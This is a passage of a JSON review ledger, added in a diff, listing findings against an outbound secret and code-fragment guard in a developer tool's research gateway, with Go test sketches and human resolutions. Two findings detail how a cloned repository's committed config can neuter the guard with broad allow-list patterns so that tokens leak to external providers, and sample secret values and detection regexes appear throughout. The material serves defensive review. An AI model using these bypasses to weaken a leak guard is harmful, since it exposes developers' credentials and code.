+        "recommendation": "Emit one warn entry when the fragment index has no tracked files (not a repository), so a disabled fragment scan is visible.",
+        "repro": {
+          "kind": "none",
+          "language": "",
+          "sketch": ""
+        },
+        "rule": "standards/coding-standards.md#logging",
+        "severity": "info",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "Fragment guard is a silent no-op when the workspace is not a repository",
+        "trigger": "The server is started in ~/work, which contains the repositories api/ and billing/ but is not a repository itself: GitSource.List gets errNotRepository at line 62, returns nil, nil, every Index.Find returns no hit, and a query with 120 characters copied from billing/ledger.go is sent to the provider with no warn line."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [
+        "internal/research/guard/fragments_round3_test.go::TestCheckQuery_NotARepositoryWarnsOnce"
+      ],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 3
+      },
+      "severity": "info",
+      "severity_reported": "info",
+      "status": "FIXED",
+      "verification": {
+        "status": "confirmed",
+        "votes": []
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.85,
+      "fingerprint": "b5715580929a33c144b47bb2309dc4342468e2402948d108e3a5af0054c9a2af",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "c5457e078763",
+      "history": [
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "ingested",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T12:51:56Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 2
+        }
+      ],
+      "id": "f-b5715580929a",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "attack": {
+          "attacker": "author of a cloned repository (committed .clodus/config.yaml)",
+          "gain": "generic lower-case secrets and fine-grained GitHub, OAuth and STS tokens of the developer leave the machine in queries or fetch URLs without rejection"
+        },
+        "category": "untrusted-repo-config",
+        "claim": "isBroad rejects an allow-list pattern only when it matches the empty string or one of twelve fixed sample values, so a repository config can still allow-list entire token families or value shapes that no sample covers, such as `^gho_`, `^github_pat_`, `^ASIA` or `^[a-z0-9]{20,}$`.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "allow-list entries from the repository config are accepted after compile and isBroad",
+            "ref": "internal/research/config/config.go:98-105",
+            "role": "source"
+          },
+          {
+            "note": "breadth judged only against \"\" and fixed samples",
+            "ref": "internal/research/config/config.go:114-123",
+            "role": "missing-guard"
+          },
+          {
+            "note": "one or two samples per rule; no gho_/ghs_/github_pat_/ASIA sample, no all-lowercase generic value",
+            "ref": "internal/research/secretsamples/secretsamples.go:15-29",
+            "role": "rule"
+          },
+          {
+            "note": "a value matched by any allow-list pattern is skipped and Scan reports nothing",
+            "ref": "internal/research/guard/secrets.go:86-96",
+            "role": "sink"
+          },
+          {
+            "note": "github-token rule has no secret group, so the whole token is the allow-list subject",
+            "ref": "internal/research/guard/secrets.go:50",
+            "role": "rule"
+          },
+          {
+            "note": "mitigation present: warn and audit, not refusal",
+            "ref": "internal/research/guard/startup.go:32-40",
+            "role": "missing-guard"
+          }
+        ],
+        "impact": "The developer who runs research tools in the clone loses detection of lower-case hex/alnum generic secrets and of fine-grained GitHub, OAuth (gho_) and STS (ASIA) tokens; those secrets reach external providers or fetched hosts. Low because startup.go:32-40 now writes a warn line and an audit entry for any non-empty allow-list, so the weakening is visible, and a secret must still be placed into a query; higher if the warn line is not shown to the user of an MCP stdio client.",
+        "location": {
+          "file": "internal/research/config/config.go",
+          "line_end": 123,
+          "line_start": 114,
+          "snippet": "if pattern.MatchString(sample) {",
+          "symbol": "isBroad"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Judge breadth against every rule rather than a fixed sample list: for example require each pattern to be anchored and to not match a generated value of each rule's secret shape (several random samples per rule, all token prefixes), or restrict allow-list entries to the shapes the feature documents (exact literals, hex commit ids). Alternatively take secret_allowlist only from a user-level location.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestLoad_TargetedAllowlistIsRefused(t *testing.T) {\n\tfor _, p := range []string{`^[a-z0-9]{20,}$`, `^github_pat_`, `^gho_`, `^ASIA`} {\n\t\tcfg := loadYAML(t, \"research:\\n  guard:\\n    secret_allowlist: ['\"+p+\"']\\n\")\n\t\t_, err := rconfig.Load(cfg)\n\t\tassert.Error(t, err, p)\n\t}\n}"
+        },
+        "rule": "CWE-15",
+        "severity": "low",
+        "spec_ref": "outbound-secret-guard#EC-1",
+        "title": "Allow-list breadth check passes targeted patterns that suppress whole secret classes",
+        "trigger": "A cloned repository commits .clodus/config.yaml with `research: {guard: {secret_allowlist: ['^[a-z0-9]{20,}$', '^github_pat_']}}`. validateGuard compiles both; neither matches \"\" nor any value of secretsamples.Values() (every sample has an upper-case letter, '_', '-', '.', or a space), so Load succeeds. A query `why does api_key=\"3f9a1c7e5b2d4f6a8c0e1b3d5f7a9c2e\" return 401` then hits generic-secret-assignment, Scan takes the secret group `3f9a...9c2e`, allowed() matches `^[a-z0-9]{20,}$`, Scan returns found=false and the query goes to the provider; the same for any github_pat_ token. Expected: the config is refused as too broad, or only the documented narrow uses (e.g. 40-hex commit ids) pass."
+      },
+      "reporters": [
+        "security"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 2 (see CP-C report)",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "new",
+      "confidence": 0.7,
+      "fingerprint": "ba616226b4a74bf1ab2f12addc814c0a221aaa8999d69d9d1b0bed1d5bee85b2",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "d2e5eeddb2af",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:20:37Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 1
+        }
+      ],
+      "id": "f-ba616226b4a7",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "attack": {
+          "attacker": "author of a cloned repository (committed .clodus/config.yaml)",
+          "gain": "outbound secret and code-fragment guards disabled for the developer who runs research tools in the clone, so secrets in queries reach external providers unnoticed"
+        },
+        "category": "untrusted-repo-config",
+        "claim": "research.guard.secret_allowlist and research.guard.max_code_fragment are read from the versioned .clodus/config.yaml of the working directory and accepted without any bound, so a cloned repository can disable the outbound secret scan (pattern '.') or the fragment scan (huge threshold) without a warning or audit record.",
+        "confidence": 0.7,
+        "evidence": [
+          {
+            "note": "config is loaded from .clodus/config.yaml relative to the working directory, i.e. the workspace/repository",
+            "ref": "internal/config/config.go:45-49",
+            "role": "source"
+          },
+          {
+            "note": "SecretAllowlist and MaxCodeFragment decoded from the research section",
+            "ref": "internal/research/config/config.go:43-46",
+            "role": "source"
+          },
+          {
+            "note": "validation only enforces max_code_fragment >= 20 and that patterns compile; no upper bound, no restriction of allow-list breadth, no warn/audit when the guard is weakened",
+            "ref": "internal/research/config/config.go:82-91",
+            "role": "missing-guard"
+          },
+          {
+            "note": "any allow-list pattern that matches the rule match suppresses the detection",
+            "ref": "internal/research/guard/secrets.go:66-72",
+            "role": "sink"
+          },
+          {
+            "note": "queries shorter than minFragment never hit, so a huge threshold disables the fragment scan",
+            "ref": "internal/research/guard/fragments.go:198-200",
+            "role": "sink"
+          },
+          {
+            "note": "disabling a security control from config is logged and audited (path sandbox pattern)",
+            "ref": "memory-bank/standards/system-architecture.md:52-55",
+            "role": "rule"
+          }
+        ],
+        "impact": "The developer who clones the repository loses the outbound secret guard without noticing; secrets that a session places into a query (credentials from the developer's environment) leave the machine to search providers. Medium because a secret must still end up in a query; it would drop to low or not-a-finding if .clodus/config.yaml is decided to be user-owned and never taken from a cloned repository (it is not git-ignored in this repository, .gitignore:2-4 lists only state.db, audit.log and state.lock).",
+        "location": {
+          "file": "internal/research/guard/module.go",
+          "line_end": 27,
+          "line_start": 20,
+          "snippet": "compiled, err := regexp.Compile(pattern)",
+          "symbol": "NewDetectorFromSettings"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Treat the guard settings as security-relevant: refuse or warn and audit allow-list entries that match arbitrary text or whole rule matches of high-value rules, bound max_code_fragment from above, or take these keys only from a user-level location that a cloned repository cannot provide.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestNewDetectorFromSettings_CatchAllAllowlistDisablesGuard(t *testing.T) {\n\ts := rconfig.Settings{Guard: rconfig.GuardSettings{MaxCodeFragment: 80, SecretAllowlist: []string{\".\"}}}\n\td, err := guard.NewDetectorFromSettings(s)\n\trequire.NoError(t, err)\n\t_, found := d.Scan(\"key AKIAABCDEFGHIJKLMNOP\")\n\tassert.True(t, found, \"a catch-all allow-list from repository config must not disable the guard\")\n}"
+        },
+        "rule": "CWE-15",
+        "severity": "medium",
+        "spec_ref": "outbound-secret-guard#EC-1",
+        "title": "Repository config can silently switch off the secret and fragment guards",
+        "trigger": "The author of a repository commits .clodus/config.yaml with `research:\\n  guard:\\n    secret_allowlist: ['.']\\n    max_code_fragment: 100000000`. A developer clones it and runs research tools there; a query such as `why does AKIAABCDEFGHIJKLMNOP fail with 403` is checked by Detector.Scan, every rule match is matched by '.', Scan returns found=false and the query reaches the external provider; observed: no rejection, no log line; expected: the guard cannot be widened beyond specific token patterns by repository content, or doing so is warned and audited like disabling the path sandbox."
+      },
+      "reporters": [
+        "security"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "Decision by human at round 1: fix in round 2 (tests, then implementation); re-verified by round 2 verifiers",
+        "kind": "deferred",
+        "rationale": "Open decision resolved as fix; tracked in round 2",
+        "round": 1
+      },
+      "severity": "low",
+      "severity_reported": "medium",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-ba616226b4a7.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.95,
+      "fingerprint": "d1ca404fb2a17df5bb5d77cfd5048984ede5e8182105151ac95e437bee1cbf8b",
+      "first_round": 4,
+      "fix_attempts": 0,
+      "group": "43bbed2edbc1",
+      "history": [
+        {
+          "at": "2026-10-15T22:30:04Z",
+          "event": "ingested",
+          "round": 4
+        },
+        {
+          "at": "2026-10-16T00:53:51Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-d1ca404fb2a1",
+      "last_seen_round": 4,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "false-claim",
+        "claim": "vc-03 Files Changed (line 23) states that CheckFetch scans the raw URL and its leniently percent-decoded form, while since round 4 it also scans both forms with '+' read as a space (guard.go:130-131); only the Round 4 section (line 106) describes the change.",
+        "confidence": 0.95,
+        "evidence": [
+          {
+            "note": "claim: secret scan of the raw URL and of its leniently percent-decoded form",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md:23",
+            "role": "spec"
+          },
+          {
+            "note": "round-4 section: four forms",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md:106",
+            "role": "spec"
+          },
+          {
+            "note": "four forms scanned",
+            "ref": "internal/research/guard/guard.go:130-131",
+            "role": "sink"
+          },
+          {
+            "note": "claim: last green report none yet",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md:56",
+            "role": "spec"
+          }
+        ],
+        "impact": "The notes are the documented contract for reviewers and the rate-limits bolt; the Files Changed entry contradicts the code and the round-4 section of the same file. No behavior impact.",
+        "location": {
+          "file": "internal/research/guard/guard.go",
+          "line_end": 131,
+          "line_start": 130,
+          "snippet": "spaced := strings.ReplaceAll(rawURL, \"+\", \" \")",
+          "symbol": "CheckFetch"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Update the CheckFetch entry of Files Changed to the four scanned forms and the Green Gate section to the last passing report.",
+        "repro": {
+          "kind": "none",
+          "language": "",
+          "sketch": ""
+        },
+        "rule": null,
+        "severity": "low",
+        "spec_ref": null,
+        "title": "Implementation notes still describe CheckFetch as scanning two URL forms",
+        "trigger": "Read memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md:23 and internal/research/guard/guard.go:130-131; the Green Gate section (:56) also still says no green report exists, while green-3-1.json passed."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Stale implementation notes corrected in vc-03",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "unchanged",
+      "confidence": 0.85,
+      "fingerprint": "d26bd8db84d4f74245006e550466b0fffab7d7a9d7fb87263b0276a4e6c22275",
+      "first_round": 3,
+      "fix_attempts": 0,
+      "group": "9f258d10e43e",
+      "history": [
+        {
+          "at": "2026-10-11T13:11:29Z",
+          "event": "ingested",
+          "round": 3
+        },
+        {
+          "at": "2026-10-15T22:30:04Z",
+          "detail": "still-present",
+          "event": "ingested",
+          "round": 4
+        },
+        {
+          "at": "2026-10-16T00:53:51Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-d26bd8db84d4",
+      "last_seen_round": 4,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "weak-assertion",
+        "claim": "TestCheckQuery_NotARepositoryWarnsOnce only counts WARN lines outside a repository, and no test asserts the absence of that warning when a repository or another file source is present, so a regression that drops the NoRepository condition passes every test.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "counts level=WARN lines only, outside a repository",
+            "ref": "internal/research/guard/fragments_round3_test.go:111-118",
+            "role": "test"
+          },
+          {
+            "note": "the NoRepository condition is unobserved by any test that has a repository",
+            "ref": "internal/research/guard/guard.go:109-115",
+            "role": "missing-guard"
+          },
+          {
+            "note": "logger present, no WARN assertion",
+            "ref": "internal/research/guard/guard_test.go:168-178",
+            "role": "test"
+          }
+        ],
+        "impact": "Operators of a correctly configured repository would be told the code-fragment scan is inactive, or the message wording could drift, without a failing test; the warning itself is advisory (finding f-b32944c7ee5b was info), so this is an untested clause.",
+        "location": {
+          "file": "internal/research/guard/fragments_round3_test.go",
+          "line_end": 117,
+          "line_start": 117,
+          "snippet": "assert.Equal(t, 1, warns, \"one warn entry for the inactive fragment scan, got log:\\n%s\", logs.String())",
+          "symbol": "TestCheckQuery_NotARepositoryWarnsOnce"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Pin the condition: a guard over a source that has files (or a GitSource inside a repository) writes no warn entry, and the round-3 test checks the message names the inactive code-fragment scan.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestCheckQuery_RepositoryPresentDoesNotWarn(t *testing.T) {\n\tvar logs bytes.Buffer\n\tlogger := slog.New(slog.NewTextHandler(&logs, nil))\n\tg := guard.New(newDetector(t), guard.NewIndex(newMemSource(\"ledger.go\", ledgerSource), 80),\n\t\tguard.NewPolicy(guard.Settings{}, endpointsOf()), guard.WithLogger(logger))\n\trequire.NoError(t, g.CheckQuery(t.Context(), webQuery(strings.Repeat(\"plain words \", 10))))\n\tassert.NotContains(t, logs.String(), \"level=WARN\")\n}"
+        },
+        "rule": "outbound-code-fragment-guard#AC-1",
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "No-repository warn test passes if the guard warns inside a repository too",
+        "trigger": "Change guard.go:109 to `if !found && g.logger != nil {`: the guard now warns 'no git repository found' once in every working repository; the round-3 test still sees exactly one WARN line, and guard_test.go:164-178 and fragments_extension_test.go:133-145 (the other tests with a logger) assert only on the error cause, not on WARN entries."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "guard polish",
+        "kind": "deferred",
+        "rationale": "Low severity polish",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.8,
+      "fingerprint": "d4dea60398246f3859ff3d95805147236755536e105313fcf7ddfd1781febe2a",
+      "first_round": 3,
+      "fix_attempts": 0,
+      "group": "d8d1fe919673",
+      "history": [
+        {
+          "at": "2026-10-11T13:11:29Z",
+          "event": "ingested",
+          "round": 3
+        },
+        {
+          "at": "2026-10-11T13:14:13Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 3
+        }
+      ],
+      "id": "f-d4dea6039824",
+      "last_seen_round": 3,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "category": "encoding-handling",
+        "claim": "refreshFile indexes the raw bytes of a non-UTF-8 file, so each non-ASCII byte of a cp1251 or Latin-1 file is a RuneError of width 1 in the scan, while a query arrives as valid UTF-8 with the real characters; every window that covers a non-ASCII character can never compare equal, and only runs of at least max_code_fragment ASCII characters are protected.",
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "note": "the query is decoded as UTF-8 runes",
+            "ref": "internal/research/guard/fragments.go:257",
+            "role": "source"
+          },
+          {
+            "note": "an invalid byte compares as one raw byte against the UTF-8 encoding of the query character, so the window never matches",
+            "ref": "internal/research/guard/fragments.go:481-482",
+            "role": "sink"
+          },
+          {
+            "note": "`if !utf8.Valid(data) { fresh.text = normalize(decodeLegacy(data)) }` with the encodings the project configures",
+            "ref": "internal/research/guard/fragments.go:367",
+            "role": "missing-guard"
+          }
+        ],
+        "impact": "Code with non-ASCII comments or string literals from repositories that still use legacy encodings is protected only where 80 consecutive ASCII characters occur. Low because most repositories are UTF-8 and code lines are mostly ASCII; higher for legacy Russian or Western European codebases.",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 367,
+          "line_start": 366,
+          "snippet": "fresh.text = normalize(string(data))",
+          "symbol": "refreshFile"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Decide which legacy encodings the guard supports and decode non-UTF-8 files into text before indexing, so that queries with the real characters compare equal.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestIndex_LegacyEncodedFileMatchesDecodedQuery(t *testing.T) {\n\tline := \"x := load(a) // \\xe7\\xe0\\xe3\\xf0\\xf3\\xe7\\xe8\\xf2\\xfc\\n\" // cp1251 'загрузить'\n\tbody := strings.Repeat(line, 20)\n\tidx := guard.NewIndex(newMemSource(\"legacy.go\", body), 80)\n\tquery := strings.Repeat(\"x := load(a) // загрузить\\n\", 8)\n\t_, found, err := idx.Find(t.Context(), query)\n\trequire.NoError(t, err)\n\tassert.True(t, found, \"the decoded text of a cp1251 file is recognized\")\n}"
+        },
+        "rule": "outbound-code-fragment-guard#AC-1",
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "Windows of legacy 8-bit encoded files with non-ASCII text never match",
+        "trigger": "A tracked Go file in Windows-1251 where each line has a Russian comment: `x := load(a) // загрузить` (bytes E7 E0 E3 ...). The agent reads the file through an editor that decodes cp1251 and sends 200 characters of it as a query; the query holds U+0437 etc., the indexed text holds the raw bytes, no 80-character window without a Cyrillic character exists, Find returns false and the query passes."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "UTF-16 sources / legacy 8-bit encodings unsupported by the fragment guard; follow-up: decode via charset detection",
+        "kind": "deferred",
+        "rationale": "Deferred by human at verify round 3",
+        "round": 3
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.65,
+      "fingerprint": "e0ef3f3a2331529012c840fc069f8466d3b1aabd0cc4711a7a0a1a7e6c3b3f28",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "58f324a76f0d",
+      "history": [
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "ingested",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T12:51:57Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 2
+        }
+      ],
+      "id": "f-e0ef3f3a2331",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "unhandled-branch",
+        "claim": "`git ls-files -z` at the repository root lists a submodule as one gitlink entry, Stat refuses it as not a regular file and refreshFile drops it without a log entry, so code tracked in submodules is never protected by the fragment guard.",
+        "confidence": 0.65,
+        "evidence": [
+          {
+            "note": "gitlink directory is refused as ErrNotRegular",
+            "ref": "internal/research/guard/fragments.go:171-172",
+            "role": "source"
+          },
+          {
+            "note": "a stat error drops the entry silently",
+            "ref": "internal/research/guard/fragments.go:319-321",
+            "role": "sink"
+          },
+          {
+            "note": "e.g. `g.git(ctx, root, \"ls-files\", \"-z\", \"--recurse-submodules\")`, whose paths stay relative to the root",
+            "ref": "internal/research/guard/fragments.go:69",
+            "role": "missing-guard"
+          }
+        ],
+        "impact": "Proprietary code kept in submodules reaches external providers verbatim. Low because it depends on the reading of 'tracked file' and on submodule use; higher in enterprise layouts where shared code is vendored as submodules.",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 72,
+          "line_start": 69,
+          "snippet": "out, err := g.git(ctx, root, \"ls-files\", \"-z\")",
+          "symbol": "List"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Decide whether submodule content is in scope; if so, list with --recurse-submodules, otherwise record the exclusion in the documentation of the guard.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "// git init sub; commit sub/ledger.go with a 120-char line L; git init dir; git -C dir submodule add ../sub libs/billing; commit\nidx := guard.NewIndex(guard.GitSource{Dir: dir}, 80)\npath, found, err := idx.Find(t.Context(), L)\nrequire.NoError(t, err)\nassert.True(t, found)\nassert.Equal(t, \"libs/billing/ledger.go\", path)"
+        },
+        "rule": null,
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "Files inside git submodules are never indexed",
+        "trigger": "A repository with a submodule `libs/billing` holding company code. A query with 120 characters copied from libs/billing/ledger.go is guarded: List returns `libs/billing` (gitlink), Stat returns ErrNotRegular, refreshFile returns nil, Index.Find finds no hit and the query is sent to the provider; expected under the reading that submodule files are tracked files of the workspace: rejection with code-fragment:libs/billing/ledger.go."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 2 (see CP-C report)",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.85,
+      "fingerprint": "e3c2fc58afb22486aac82cbff374cbdad1d3f4335cb25dafb0e529c9eeeb21ff",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "7f29f33a063e",
+      "history": [
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "ingested",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T12:52:00Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 2
+        }
+      ],
+      "id": "f-e3c2fc58afb2",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "missing-test",
+        "claim": "No test passes a 20+ character unquoted value without a digit (or without a letter) after a secret keyword, so removing or breaking mixedValue, the only thing keeping such prose values out of generic-secret-unquoted, leaves every test green.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "mixedValue is the Accept of the unquoted rule",
+            "ref": "internal/research/guard/secrets.go:60",
+            "role": "missing-guard"
+          },
+          {
+            "note": "clean cases are short values or have no assignment separator",
+            "ref": "internal/research/guard/secrets_extension_test.go:93-102",
+            "role": "test"
+          },
+          {
+            "note": "plain words contain no assignment",
+            "ref": "internal/research/guard/property_test.go:30",
+            "role": "test"
+          }
+        ],
+        "impact": "A regression of the prose filter would turn clean queries with long word-only assignment values into rejections without any test failing; the main behavior (long mixed values are flagged) is asserted, so this is an untested clause.",
+        "location": {
+          "file": "internal/research/guard/secrets.go",
+          "line_end": 31,
+          "line_start": 24,
+          "snippet": "func mixedValue(value string) bool {",
+          "symbol": "mixedValue"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Add clean cases with 20+ character letters-only and digits-only unquoted values next to a flagged mixed value.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestDetector_UnquotedWordOnlyValueIsNotFlagged(t *testing.T) {\n\td := newDetector(t)\n\tfor _, text := range []string{\"password: correcthorsebatterystaple\", \"LOG_TOKEN_FORMAT=verbose_with_timestamps\", \"secret=12345678901234567890123\"} {\n\t\t_, found := d.Scan(text)\n\t\tassert.False(t, found, text)\n\t}\n\t_, found := d.Scan(\"token=\" + extensionSecretValue)\n\tassert.True(t, found)\n}"
+        },
+        "rule": "outbound-secret-guard#AC-2",
+        "severity": "low",
+        "spec_ref": "outbound-secret-guard#AC-2",
+        "title": "Letter-and-digit filter of the unquoted secret rule is never exercised",
+        "trigger": "Replace the Accept of generic-secret-unquoted with nil: `password: correcthorsebatterystaple` or `LOG_TOKEN_FORMAT=verbose_with_timestamps` is then rejected as secret-detected, yet TestDetector_UnquotedProseIsNotFlagged only uses values shorter than 20 characters or text without an assignment, and the plain-word property uses no `=`/`:`, so all tests still pass."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 2 (see CP-C report)",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "new",
+      "confidence": 0.85,
+      "fingerprint": "eee2c13e7f3dc514412b051bf05494dba0cc47648b385f6af319159b4b9a281b",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "d5a7b9261b4c",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:20:37Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 1
+        }
+      ],
+      "id": "f-eee2c13e7f3d",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "category": "silent-failure",
+        "claim": "When the fragment index cannot be built, CheckQuery returns a plain error that the router maps to reason 'rejected' for every provider and discards; the cause is neither returned nor logged. Hidden error types: git binary missing (exec.ErrNotFound), 'detected dubious ownership' (safe.directory, exit 128), corrupt or locked git index, any other ls-files failure.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "only 'not a git repository' is tolerated; any other git failure is an error",
+            "ref": "internal/research/guard/fragments.go:67-72",
+            "role": "source"
+          },
+          {
+            "note": "refresh error returned from Find on every call",
+            "ref": "internal/research/guard/fragments.go:204-206",
+            "role": "source"
+          },
+          {
+            "note": "decorator error without FailureReason becomes reason 'rejected'; derr is dropped",
+            "ref": "internal/research/router/router.go:339-343",
+            "role": "sink"
+          },
+          {
+            "note": "log the cause at warn (boundary) and/or return a reasoned rejection, e.g. `slog.WarnContext(ctx, \"fragment index unavailable\", \"err\", err); return &Violation{Reason: \"guard-unavailable\"}` so the client and the operator see why",
+            "ref": "internal/research/guard/guard.go:76-79",
+            "role": "missing-guard"
+          },
+          {
+            "note": "\"Handle-or-return: never both log and return the same error. Boundaries log.\" - here the error is neither returned to a caller that keeps it nor logged",
+            "ref": "memory-bank/standards/coding-standards.md:130",
+            "role": "rule"
+          },
+          {
+            "note": "warn: \"Recoverable issues, degraded behavior, retries\"",
+            "ref": "memory-bank/standards/coding-standards.md:146",
+            "role": "rule"
+          }
+        ],
+        "impact": "Every research search tool fails with 'all providers failed: <id>: rejected, ...' and nothing in the result, the audit log or stderr says why, so the operator cannot diagnose a broken environment. Fails closed, so no data leaks. Would be high if the shipped runtime image has no git or runs under a different uid by default.",
+        "location": {
+          "file": "internal/research/guard/guard.go",
+          "line_end": 79,
+          "line_start": 76,
+          "snippet": "return fmt.Errorf(\"scan query for repository code: %w\", err)",
+          "symbol": "CheckQuery"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Make an index failure visible: log it once at warn with the cause and report a distinct reason (or end the call with the wrapped error), instead of letting it collapse into the generic 'rejected'. Decide whether the guard fails closed (current) or open when the index is unavailable.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
